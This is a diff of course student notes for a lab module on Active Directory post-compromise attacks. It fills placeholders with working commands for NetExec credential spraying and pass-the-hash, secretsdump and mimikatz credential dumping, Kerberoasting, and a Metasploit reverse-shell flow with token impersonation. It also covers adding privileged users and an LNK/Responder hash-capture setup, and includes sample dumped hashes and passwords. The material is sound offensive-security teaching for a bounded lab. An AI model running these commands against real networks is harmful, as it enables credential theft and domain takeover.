@@ -2,14 +2,19 @@
 id: M08-STUDENT-NOTES
 title: M08 Student Notes
 type: student-notes
-status: in-review
-version: "0.9.0"
+status: validated
+version: "1.0.0"
 owner: TCOD
 audience: [student]
 export: include
-last_reviewed: 2026-08-05
+last_reviewed: 2026-08-31
 tags: [active-directory, post-compromise, credential-access, kerberoasting, token-impersonation]
 module: M08
+reviewers:
+  - technical-reviewer
+  - instructional-reviewer
+approved_by: TCOD
+release_date: 2026-08-31
 ---
 
 # M08 — AD Post-Compromise Attacks
@@ -67,8 +72,8 @@ Pass attacks reuse valid authentication material. They are not magic privilege e
 
 If you have a valid username and cracked or provided password, you can test where that credential works in the approved LAB-03 range.
 
-```text
-<PLACEHOLDER - CODE TO EXECUTE NXC SMB WITH CREDS AND USER ON WHOLE SUBNET>
+```bash
+nxc smb <subnet-cidr> -u <username> -p <password>
 ```
 
 Record account used, target or subnet, authentication success or failure, whether `Pwn3d!` appears, what that indicator means, and evidence path.
@@ -102,25 +107,19 @@ For lateral movement or remote administration, the compromised account usually n
 Instructor-directed Impacket step:
 
 ```text
-<PLACEHOLDER - USE IMPACKET-SECRETDUMP DUMP SECRETS VIA W.WHITE ON HEISENBERG>
+impacket-secretsdump '<domain>/<username>:<password>@<target-ip>'
 ```
 
 NXC pass-the-hash step:
 
 ```text
-<PLACEHOLDER - CODE TO EXECUTE NXC SMB PASS-THE-HASH AND USER>
+nxc smb <target-ip> -u <username> -H <hash> -d <domain>
 ```
 
 NXC local-auth example:
 
 ```text
-<PLACEHOLDER - CODE TO RUN NXC WITH LOCAL AUTH ON ADMINISTRATOR (LOCAL) USING HIS HASH AND --LOCAL-AUTH OPTION>
-```
-
-NXC database awareness:
-
-```text
-<PLACEHOLDER - nxcdb demo>
+nxc smb <target-ip> -u <local-username> -H <hash> --local-auth
 ```
 
 > [!tip] Password, hash, and local auth are different decisions
@@ -137,6 +136,109 @@ NXC database awareness:
 | Evidence | File path, screenshot, or copied terminal snippet |
 | Interpretation | What this proves and what it does not prove |
 | Boundary | What activity stops here or moves to M09 |
+
+### NXC database awareness:
+`nxcdb` is NetExec’s interactive database shell. NetExec automatically stores discovered/used credentials and other protocol-specific information in SQLite databases under `~/.nxc/workspaces/`. Each workspace has separate databases such as `smb.db`, `ldap.db`, etc
+
+```
+nxcdb
+```
+
+You’ll get something like:
+
+```
+nxcdb (default) >
+```
+
+The most useful first commands are:
+
+```
+help
+workspace list
+proto smb
+help
+hosts
+creds
+shares
+```
+
+For example, a typical session to see what NetExec has stored:
+
+```
+$ nxcdb
+
+nxcdb (default) > workspace list
+
+nxcdb (default) > proto smb
+nxcdb (default)(smb) > help
+
+nxcdb (default)(smb) > hosts
+nxcdb (default)(smb) > creds
+nxcdb (default)(smb) > shares
+```
+
+`hosts` shows systems stored in the selected protocol database, while `creds` shows stored credentials/hashes and `shares` shows discovered SMB shares. Depending on the current NetExec version/protocol, you may also see commands such as:
+
+```
+groups
+dpapi
+wcc
+export
+clear_database
+```
+
+Use:
+
+```
+help hosts
+help creds
+help shares
+help export
+```
+
+to see the exact syntax supported by your installed version. The current official documentation specifically recommends using `help <topic>` because commands differ between protocol databases.
+
+##### Workspaces
+
+NetExec separates engagements using workspaces:
+
+```
+workspace list
+workspace create lab
+workspace lab
+workspace default
+```
+
+For example:
+
+```
+nxcdb (default) > workspace create test
+nxcdb (test) > workspace default
+nxcdb (default) >
+```
+
+The files themselves are stored in:
+
+```
+~/.nxc/workspaces/
+```
+
+So you can also inspect them from Linux:
+
+```
+find ~/.nxc/workspaces -maxdepth 2 -type f
+```
+
+You may see something similar to:
+
+```
+~/.nxc/workspaces/default/smb.db
+~/.nxc/workspaces/default/ldap.db
+~/.nxc/workspaces/default/winrm.db
+```
+
+NetExec loads the database corresponding to the selected protocol from the active workspace.
+
 
 ## 2. Windows Credential Storage and Process Context
 
@@ -176,20 +278,24 @@ Credential dumping is sensitive because it can expose reusable secrets. In M08, 
 Impacket examples:
 
 ```text
-<PLACEHOLDER - IMPACKET SECRETSDUMP ON HEISENBERG WITH USERNAME+PASSWORD>
+impacket-secretsdump '<domain>/<username>:<password>@<target-ip>'
 ```
 
 ```text
-<PLACEHOLDER - IMPACKET SECRETSDUMP ON HEISENBERG WITH USERNAME+HASH>
+impacket-secretsdump '<local-username>@<target-ip>' -hashes <hash>
 ```
 
-NXC example:
+NXC examples:
 
 ```text
-<PLACEHOLDER - NXC SAM LSA -M LSASSY>
+nxc smb <taget-ip> -u <username> -p <password> --sam
+
+nxc smb <taget-ip> -u <username> -p <password> --lsa
+
+nxc smb <taget-ip> -u <username> -p <password> -M lsassy
 ```
 
-The current lab flow can be summarized as:
+The current course lab flow can be summarized as:
 
 ```text
 LLMNR result → cracked w.white material → credential use → new login
@@ -207,7 +313,7 @@ echo '<NT HASH PART>' > ntlm.txt
 Then follow the approved cracking workflow:
 
 ```text
-<PLACEHOLDER - HASHCAT MODE 1000 FOR NTLMv1>
+hashcat -m 1000 ntlm.hash /usr/share/wordlists/rockyou.txt
 ```
 
 > [!warning] Cracking is not guaranteed
@@ -226,17 +332,46 @@ An **SPN** is the Kerberos name that maps a service instance to the AD account r
 > [!note] Lab impact lesson
 > LAB-03 intentionally demonstrates why service accounts should not be highly privileged. A Kerberoast result that exposes privileged service-account material is an M08 impact lesson; broader domain compromise remains M09.
 
-```text
-<PLACEHOLDER - CODE TO USE `impacket-GetUserSPNs`>
+Enumeration:
+```
+impacket-GetUserSPNs <domain>/<username>:<password> -dc-ip <dc-ip>
 ```
 
-```text
-<PLACEHOLDER - CRACK CAPTURED HASH FOR SERVICE ACCOUNT use -m 13100>
+This authenticates to the domain controller and **enumerates accounts that have Service Principal Names (SPNs)**. In practice, it tells you which domain accounts are candidates for Kerberoasting, along with SPN-related information.
+
+Execution:
+
+```bash
+impacket-GetUserSPNs <domain>/<username>:<password> -dc-ip <dc-ip> -request
 ```
 
-```text
-<PLACEHOLDER - THIS USER IS DOMAIN ADMIN - SHOWCASE IT AND EXPLAIN WHY NEVER ALLOW A SERVICE ACCOUNT TO BE DOMAIN ADMIN - ideally no admin at all>
+On environments where **RC4 is disabled**, this one-line workflow may fail with older Impacket versions because they may attempt to use RC4 during Kerberos authentication or ticket negotiation.
+
+Modern Active Directory configurations increasingly prefer or require **AES128/AES256**. Newer Impacket versions include options to avoid RC4, but if the installed Kali package does not support that behavior, obtain a Kerberos TGT first and then reuse the resulting credential cache:
+```bash
+impacket-getTGT '<domain>/<username>:<password>' -dc-ip <dc-ip>
+
+export KRB5CCNAME=<username>.ccache
+
+impacket-GetUserSPNs <domain>/<username> -k -no-pass  -dc-ip <dc-ip> -request
 ```
+Here, `getTGT` obtains a TGT using an encryption type accepted by the KDC. `GetUserSPNs` then uses that cached Kerberos credential instead of performing password-based authentication again.
+
+The **TGT encryption type and the requested service-ticket encryption type are separate**. Even if the TGT uses AES, the returned TGS may use AES or RC4 depending on the KDC policy and the target service account's supported encryption types.
+
+Save obtained hash into a file and crack:
+```text
+# RC4
+hashcat -m 13100 hash.txt /usr/share/wordlists/rockyou.txt -O
+
+# AES256
+hashcat -m 19700 hash.txt /usr/share/wordlists/rockyou.txt
+```
+
+>[!note] Common TGS hash prefixes
+>$krb5tgs$23$...  = RC4
+$krb5tgs$17$...  = AES128
+$krb5tgs$18$...  = AES256
 
 Record the account and SPN observed, ticket/hash artifact path, cracking result or fallback result, privilege impact, mitigation note, and stop boundary before M09.
 
@@ -256,32 +391,86 @@ At M08 depth, remember that delegate-style context is associated with interactiv
 The course uses Metasploit with Incognito for this controlled lab demonstration and student-follow activity.
 
 ```text
-<PLACEHOLDER - EXACT METASPLOIT FLOW>
+msfconsole
+
+msf > use exploit/windows/smb/psexec
+
+msf exploit(windows/smb/psexec) > set payload windows/x64/meterpreter/reverse_tcp
+
+msf exploit(windows/smb/psexec) > set rhosts <target-ip>
+
+msf exploit(windows/smb/psexec) > set smbuser <username>
+
+msf exploit(windows/smb/psexec) > set smbpass <password>
+
+msf exploit(windows/smb/psexec) > set smbdomain <domain>
+
+msf exploit(windows/smb/psexec) > set lhost <attacker-ip>
+
+msf exploit(windows/smb/psexec) > run
+
+meterpreter > shell
+
+C:\Windows\system32>whoami
+
+C:\Windows\system32>^C
+Terminate channel 1? [y/N]  y
+
+meterpreter > load incognito
 ```
 
 ```text
-<PLACEHOLDER - EXACT METASPLOIT FLOW - LOAD INCOGNITO AND DEMONSTRATE>
+meterpreter > help
+
+
+Incognito Commands
+==================
+
+    Command                   Description
+    -------                   -----------
+    add_group_user            Attempt to add a user to a global group with all tokens
+    add_localgroup_user       Attempt to add a user to a local group with all tokens
+    add_user                  Attempt to add a user with all tokens
+    impersonate_token         Impersonate specified token
+    list_tokens               List tokens available under current user context
+    snarf_hashes              Snarf challenge/response hashes for every token
 ```
 
 ```text
-<PLACEHOLDER - CODE TO LIST TOKENS>
+meterpreter > list_tokens -u
 ```
 
 ```text
-<PLACEHOLDER - CODE TO IMPERSONATE DOMAIN ADMIN>
+meterpreter > shell
+# add new user
+C:\Windows\system32>net user /add ehrmantraut Password1@ /domain
+# add to local backup operators
+C:\Windows\system32>net localgroup "backup operators" ehrmantraut /add
+# enable winRM connection
+C:\Windows\system32>net localgroup "remote management users" ehrmantraut /add
+# check membership in groups
+C:\Windows\system32>net user ehrmantraut /domain
 ```
 
-Bounded proof step. In student material, use a placeholder for the password. The approved proof is to create or validate `ehrmantraut` and place that account in Backup Operators, not Domain Admins. This creates a tracked M09 handoff state for backup-mediated `NTDS.dit` exposure.
+Bounded proof step. The approved proof is to create or validate `ehrmantraut` and place that account in Backup Operators, not Domain Admins. This creates a tracked M09 handoff state for backup-mediated `NTDS.dit` exposure.
 
-```text
-<PLACEHOLDER - CODE TO USE SHELL, NET USER AND ADD NEW USER AND ADD HIM TO BACKUP OPERATORS GROUP>
+#### `net group` vs. `net localgroup`
+
+Use **`net localgroup`** to manage membership in local or built-in groups, such as `Backup Operators`:
+
+```
+net localgroup "Backup Operators" <USERNAME> /add
 ```
 
-Validation proof:
+Use **`net group`** with the `/domain` option to manage membership in Active Directory domain groups, such as `Domain Admins`:
 
-```text
-<PLACEHOLDER - CODE TO VALIDATE ehrmantraut BACKUP OPERATORS MEMBERSHIP>
 ```
+net group "Domain Admins" <USERNAME> /add /domain
+```
+
+**Rule of thumb:** `net localgroup` manages local/built-in groups, while `net group ... /domain` manages domain groups.
+
+After this segment, confirm that the proof user, Backup Operators and Remote Management Users membership are recorded as the intended M09 handoff state. If M09 will not follow in the same lab run, remove the membership/account or restore the snapshot as directed. Record the handoff or reset decision.
 
 > [!danger] High-impact proof
 > Adding a user to a privileged group is high-impact even in a lab. Do it only when the instructor directs it, only in LAB-03, and only as a bounded proof. Record the action, the Backup Operators membership, and whether the state is preserved for M09 or cleaned up/reset.
@@ -297,22 +486,33 @@ Place approved LNK artifact → controlled trigger occurs → listener observes 
 > [!info] Something must trigger the file
 > LNK attacks are not magic. The file must be placed where the test user can reach it, the listener must be ready, and the controlled trigger must occur.
 
-Generate the LNK file:
+Generate the LNK file on windows host using PowerShell (use `capncook` machine and `j.pinkman:Password2`):
 
-```text
-<PLACEHOLDER - CODE TO GENERATE LNK FILE>
+```powershell
+$objShell = New-Object -ComObject WScript.shell 
+$lnk = $objShell.CreateShortcut("C:\test.lnk") 
+$lnk.TargetPath = "\\10.10.10.1\@test.png" 
+$lnk.WindowStyle = 1 
+$lnk.IconLocation = "%windir%\system32\shell32.dll, 3" 
+$lnk.Description = "Test" 
+
+$lnk.HotKey = "Ctrl+Alt+T" 
+$lnk.Save()
 ```
+
+>[!info] Script location
+>Script code is saved on `capncook` `j.pinkman` desktop - LNK_FILE.txt
 
 Transfer it to the designated location:
 
 ```text
-<PLACEHOLDER - TO TRANSFER LNK TO DESIGNATED LOCATION>
+Open Explorer and move link file to `\\hermanos-dc\BlueSky` and close explorer.
 ```
 
 Run the listener:
 
 ```text
-<PLACEHOLDER - CODE TO RUN RESPONDER>
+sudo responder -I <interface> -dP
 ```
 
 Record location, listener start time, controlled trigger time, captured output or controlled absence, and cleanup status.
@@ -322,9 +522,10 @@ Record location, listener start time, controlled trigger time, captured output o
 NXC can automate a similar workflow through Slinky when conditions support it. Your instructor may demonstrate this if time allows.
 
 ```text
-<PLACEHOLDER - NXC COMMAND USING SLINKY>
+nxc smb <target-ip> -d <domain> -u <username> -p <password> -M slinky -o NAME=<file-name> server=<attacker-ip>
 ```
 
+- slinky is build in module, it will look for shared file accessible for our user, if there is it will upload the link file for us
 ## 8. GPP `cPassword` Attacks
 
 GPP `cPassword` is awareness-only in M08.
@@ -344,11 +545,59 @@ M08 uses it only to show why credential material on Windows hosts is sensitive a
 
 Instructor-directed workflow:
 
-```text
-<PLACEHOLDER CODE TO DOWNLOAD, TRANSFER AND USE MIMIKATZ>
+Navigate to `mimikatz` location and run python http server:
+
+```bash
+python3 -m http.server 80 
 ```
 
-Output should be summarized or placeholderized as directed. Do not paste broad credential-dumping output into your general notes.
+Open `virtualbox` and login to `capncook` using `w.white:Password1`. Open `edge` and navigate to `10.10.10.1` and download `mimikatz` - select to `keep` when downloading.cd c:us
+
+Start `cmd` as `administrator` and navigate to `mimikatz` location then execute:
+```cmd
+.\mimikatz.exe
+
+privilege::debug
+sekurlsa::logonPasswords
+```
+
+Expected output:
+```cmd
+<SNIP>
+Authentication Id : 0 ; 5556679 (00000000:0054c9c7)
+Session           : CachedInteractive from 2
+User Name         : Administrator
+Domain            : LOSPOLLOS
+Logon Server      : HERMANOS-DC
+Logon Time        : 8/31/2026 2:44:56 AM
+SID               : S-1-5-21-2146669661-3929778639-2536249391-500
+
+msv :
+  [00000003] Primary
+  * Username : Administrator
+  * Domain   : LOSPOLLOS
+  * NTLM     : 920ae267e048417fcfe00f49ecbd4b33
+  * SHA1     : 980b0585a46a18e462561c0dd564fa1fef27f2bf
+  * DPAPI    : af278b024ba52d1694b1148831610749
+
+tspkg :
+
+wdigest :
+  * Username : Administrator
+  * Domain   : LOSPOLLOS
+  * Password : (null)
+
+kerberos :
+  * Username : Administrator
+  * Domain   : LOSPOLLOS.LOCAL
+  * Password : P@$$w0rd!
+
+ssp : KO
+credman :
+<SNIP>
+```
+
+The plaintext credential shown under Credential Manager is present because a network file share has been mounted and configured to reconnect automatically. To support this persistent connection, Windows has stored the associated credentials, allowing the password to be recovered in plaintext from the credential store.
 
 Record host, current user context, tool category, observed credential-material category, whether the result relates to a saved credential, live session, or other lab condition, no-evasion statement, and evidence path.
 
